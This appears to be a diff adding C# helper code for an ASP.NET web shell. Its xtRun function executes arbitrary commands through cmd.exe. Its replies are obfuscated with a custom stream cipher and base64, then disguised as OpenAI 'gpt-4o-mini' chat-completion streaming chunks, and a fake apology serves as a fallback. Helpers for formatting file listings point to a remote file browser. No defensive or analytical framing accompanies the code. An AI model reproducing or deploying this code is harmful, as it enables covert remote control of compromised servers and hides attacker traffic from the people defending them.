@@ -1,0 +1,112 @@
+static string XTK = "{{KEY}}";
+
+static string xtCrypt(string s) {
+    string a = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    int[] st = new int[256];
+    for (int i = 0; i < 256; i++) { st[i] = i; }
+    int j = 0;
+    for (int i = 0; i < 256; i++) {
+        j = (j + st[i] + XTK[i & 15] + ((i * 29) & 255)) & 255;
+        int t = st[i]; st[i] = st[j]; st[j] = t;
+        st[i] = (st[i] + XTK[(i + 5) & 15]) & 255;
+    }
+    System.Text.StringBuilder o = new System.Text.StringBuilder();
+    int x = 0; int c = 0;
+    for (int q = 0; q < s.Length; q++) {
+        x = (x + 1) & 255;
+        j = (j + st[x] + c) & 255;
+        int t = st[x]; st[x] = st[j]; st[j] = t;
+        t = (st[x] + st[j] + c) & 255;
+        int r = ((t << 3) | (t >> 5)) & 255;
+        int u = (t ^ r ^ XTK[c & 15]) & 63;
+        char ch = s[q];
+        int idx = a.IndexOf(ch);
+        if (idx < 0) { o.Append(ch); } else { o.Append(a[idx ^ u]); }
+        c = (c + 1) & 255;
+    }
+    return o.ToString();
+}
+
+static string xtB64(byte[] b) { return System.Convert.ToBase64String(b); }
+
+static byte[] xtB64d(string s) {
+    try { return System.Convert.FromBase64String(s); } catch { return null; }
+}
+
+static string xtSse(string content) {
+    System.Text.StringBuilder b = new System.Text.StringBuilder();
+    string id = "chatcmpl-" + System.Guid.NewGuid().ToString("N").Substring(0, 24);
+    long ts = (long)(System.DateTime.UtcNow - new System.DateTime(1970, 1, 1)).TotalSeconds;
+    string model = "gpt-4o-mini";
+    b.Append("data: {\"id\":\"").Append(id).Append("\",\"object\":\"chat.completion.chunk\",\"created\":")
+        .Append(ts).Append(",\"model\":\"").Append(model)
+        .Append("\",\"choices\":[{\"index\":0,\"delta\":{\"role\":\"assistant\",\"content\":\"\"},\"finish_reason\":null}]}\r\n\r\n");
+    for (int i = 0; i < content.Length; i += 60) {
+        int end = i + 60;
+        if (end > content.Length) { end = content.Length; }
+        b.Append("data: {\"id\":\"").Append(id).Append("\",\"object\":\"chat.completion.chunk\",\"created\":")
+            .Append(ts).Append(",\"model\":\"").Append(model)
+            .Append("\",\"choices\":[{\"index\":0,\"delta\":{\"content\":\"").Append(content.Substring(i, end - i))
+            .Append("\"},\"finish_reason\":null}]}\r\n\r\n");
+    }
+    b.Append("data: {\"id\":\"").Append(id).Append("\",\"object\":\"chat.completion.chunk\",\"created\":")
+        .Append(ts).Append(",\"model\":\"").Append(model)
+        .Append("\",\"choices\":[{\"index\":0,\"delta\":{},\"finish_reason\":\"stop\"}]}\r\n\r\n");
+    b.Append("data: [DONE]\r\n\r\n");
+    return b.ToString();
+}
+
+static void xtReply(System.Web.HttpContext c, bool ok, byte[] msg) {
+    string plain = "x2|" + (ok ? "ok" : "err") + "|" + xtB64(msg);
+    string enc = xtCrypt(xtB64(System.Text.Encoding.UTF8.GetBytes(plain)));
+    c.Response.ContentType = "text/event-stream; charset=utf-8";
+    c.Response.Cache.SetCacheability(System.Web.HttpCacheability.NoCache);
+    c.Response.Write(xtSse(enc));
+    c.Response.Flush();
+}
+
+static void xtFallback(System.Web.HttpContext c) {
+    c.Response.ContentType = "text/event-stream; charset=utf-8";
+    c.Response.Cache.SetCacheability(System.Web.HttpCacheability.NoCache);
+    c.Response.Write(xtSse("I'm sorry, but I couldn't finish generating a response. Please try again."));
+    c.Response.Flush();
+}
+
+static byte[] xtReadAll(System.IO.Stream s) {
+    System.IO.MemoryStream m = new System.IO.MemoryStream();
+    byte[] b = new byte[8192];
+    int n;
+    while ((n = s.Read(b, 0, b.Length)) > 0) {
+        m.Write(b, 0, n);
+    }
+    return m.ToArray();
+}
+
+static byte[] xtRun(string cmd, string cwd) {
+    if (cmd == null || cmd.Length == 0) { return new byte[0]; }
+    try {
+        System.Diagnostics.ProcessStartInfo psi =
+            new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c " + cmd + " 2>&1");
+        psi.UseShellExecute = false;
+        psi.RedirectStandardOutput = true;
+        psi.RedirectStandardError = false;
+        psi.CreateNoWindow = true;
+        if (cwd != null && cwd.Length > 0) { psi.WorkingDirectory = cwd; }
+        using (System.Diagnostics.Process p = System.Diagnostics.Process.Start(psi)) {
+            byte[] o = xtReadAll(p.StandardOutput.BaseStream);
+            p.WaitForExit(60000);
+            return o;
+        }
+    } catch (System.Exception e) {
+        return System.Text.Encoding.UTF8.GetBytes("ERR: " + e.Message);
+    }
+}
+
+static string xtFmt(long ms) {
+    return new System.DateTime(1970, 1, 1, 0, 0, 0, System.DateTimeKind.Utc)
+        .AddMilliseconds((double)ms).ToLocalTime().ToString("yyyy-MM-dd HH:mm:ss");
+}
+
+static string xtPerm(bool isDir) {
+    return isDir ? "drwxr-xr-x" : "-rw-r--r--";
+}
